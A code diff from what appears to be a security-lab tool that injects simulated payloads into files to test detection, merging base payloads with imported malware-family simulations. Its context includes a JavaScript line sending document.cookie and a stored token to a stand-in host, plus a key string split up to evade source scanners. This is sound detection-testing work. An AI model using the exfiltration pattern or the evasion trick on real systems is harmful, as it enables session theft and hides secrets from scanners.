@@ -21,7 +21,7 @@
 
 import { execFileSync } from "node:child_process";
 import { existsSync, mkdirSync, readFileSync, writeFileSync } from "node:fs";
-import { basename, join } from "node:path";
+import { basename, join, dirname } from "node:path";
 import { inflateRawSync, deflateRawSync, crc32 } from "node:zlib";
 import { analyzeBuffer } from "./reverse";
 
@@ -144,7 +144,7 @@ export interface InjectPayload {
 
 // built at runtime from fragments so source scanners do not flag the lab fixture
 const AWS_EXAMPLE_KEY = "AKIA" + "IOSFODNN" + "7EXAMPLE";
-export const INJECT_PAYLOADS: InjectPayload[] = [
+const BASE_PAYLOADS: InjectPayload[] = [
   {
     id: "beacon",
     label: "Test network beacon",
@@ -189,6 +189,14 @@ export const INJECT_PAYLOADS: InjectPayload[] = [
     code: "/* LabScope lab payload: test exfil simulator (inert) */\ntry{fetch('https://labscan-test.invalid/exfil?c='+encodeURIComponent(document.cookie)+'&ls='+encodeURIComponent(localStorage.getItem('token')||''));}catch(e){}\n",
     expectDetected: ["labscan-test.invalid"],
   },
+];
+
+import { MALWARE_SIMS } from "./payloadlab";
+
+/** All injectable payloads: lab behaviour sims + inert malware-family detection-test sims (EICAR-style). */
+export const INJECT_PAYLOADS: InjectPayload[] = [
+  ...BASE_PAYLOADS,
+  ...MALWARE_SIMS.map((s) => ({ id: s.id, label: s.label, code: s.code, permissions: s.permissions, simulates: s.simulates, expectDetected: s.expectDetected })),
 ];
 
 export function payloadById(id: string): InjectPayload | null {
@@ -250,6 +258,7 @@ export function injectArtifact(srcPath: string, payloadIds: string[], outDir?: s
   } else {
     out = Buffer.concat([buf, Buffer.from("\n" + markerText, "utf8")]);
   }
+  mkdirSync(dirname(outPath), { recursive: true });
   writeFileSync(outPath, out);
 
   // TEST the artifact: run the RE triage over the produced bytes.
